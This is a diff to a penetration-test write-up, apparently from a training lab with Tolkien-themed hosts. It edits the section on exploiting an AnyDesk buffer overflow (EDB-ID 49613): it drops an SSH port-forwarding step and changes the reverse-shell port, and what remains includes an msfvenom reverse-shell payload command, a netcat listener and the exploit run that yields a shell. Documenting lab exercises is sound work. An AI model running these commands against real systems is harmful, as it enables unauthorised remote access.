@@ -164,31 +164,19 @@ These credentials provided the necessary access point to reach systems on the in
 
 The initial system compromise was achieved through exploitation of the AnyDesk buffer overflow vulnerability. The exploitation process required careful preparation and execution:
 
-### Step 1: Port Forwarding Setup
+### Step 1: Connecting to `fw-rivendell`
 
-Due to network segmentation, a port forwarding tunnel was established through the Rivendell gateway to access AnyDesk on Shadowfax. This was configured on the attacking machine (_Figure 3.1_):
-
-```bash
-# Note: This command is run on your local attacking machine, not on fw-rivendell
-ssh -L 9111:10.0.6.52:7070 elrond@fw-rivendell.shire.org
-```
-
-<div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-1-port-forward" />
-<br>
-<b>Figure 3.1: SSH port forwarding tunnel configuration</b>
-</div><br>
 
 ### Step 2: Exploit Preparation
 
 The AnyDesk exploit (EDB-ID: 49613) was downloaded and modified for Python 3 compatibility. The exploit required generation of shellcode using msfvenom (_Figure 3.2_):
 
 ```bash
-msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.6.50 LPORT=6666 -b "\x00\x25\x26" -f python -v shellcode
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.6.50 LPORT=4449 -b "\x00\x25\x26" -f python -v shellcode
 ```
 
 <div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-2-msfvenom" />
+<img width="900" height="374" alt="{7214453C-844F-4D23-98E8-BB90D611BE32}" src="https://github.com/user-attachments/assets/2d39e2eb-9f9b-45c9-85f4-3dc41c30045a" />
 <br>
 <b>Figure 3.2: Msfvenom payload generation</b>
 </div><br>
@@ -196,7 +184,7 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.6.50 LPORT=6666 -b "\x00\x25\
 The generated shellcode was inserted into the exploit script, replacing the existing shellcode variable (_Figure 3.3_).
 
 <div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-3-shellcode-update" />
+<img width="932" height="498" alt="{E8288DB5-F95F-43C3-888D-551B33A4FEE9}" src="https://github.com/user-attachments/assets/03f7e434-567c-438f-9c97-29b7270cfa84" />
 <br>
 <b>Figure 3.3: Updated exploit script with new shellcode</b>
 </div><br>
@@ -206,11 +194,11 @@ The generated shellcode was inserted into the exploit script, replacing the exis
 On the Rivendell gateway (elrond@fw-rivendell), a netcat listener was established to catch the reverse shell (_Figure 3.4_):
 
 ```bash
-nc -nlvp 6666
+nc -nlvp 4449
 ```
 
 <div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-4-nc-listener" />
+<img width="291" height="33" alt="{1A8AA670-9B2D-4021-B06E-6141859F8884}" src="https://github.com/user-attachments/assets/2514f842-ada5-4ea6-a335-c8b9a33c855b" />
 <br>
 <b>Figure 3.4: Netcat listener waiting for connection</b>
 </div><br>
@@ -220,11 +208,11 @@ nc -nlvp 6666
 With the listener active, the exploit was executed from the attacking machine (_Figure 3.5_):
 
 ```bash
-python3 david.py
+python3 exploit.py
 ```
 
 <div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-5-exploit-run" />
+<img width="943" height="133" alt="{982A666E-FAC5-4DC7-AB47-EC27B6680BDC}" src="https://github.com/user-attachments/assets/011f5489-fc9a-48fc-895e-8af257ddbb0b" />
 <br>
 <b>Figure 3.5: Exploit execution sending payload to target</b>
 </div><br>
@@ -232,7 +220,7 @@ python3 david.py
 The exploit successfully triggered the buffer overflow, establishing a reverse shell connection to the Rivendell gateway as the `theoden` user (_Figure 3.6_).
 
 <div align="center">
-<img src="https://github.com/user-attachments/assets/figure-3-6-shell-received" />
+<img width="426" height="83" alt="{AD1D066E-115A-4D9D-A114-F6E49ACAE452}" src="https://github.com/user-attachments/assets/0d6cdbaa-6794-4621-8cd0-9469c045f99a" />
 <br>
 <b>Figure 3.6: Successful reverse shell as theoden user</b>
 </div><br>
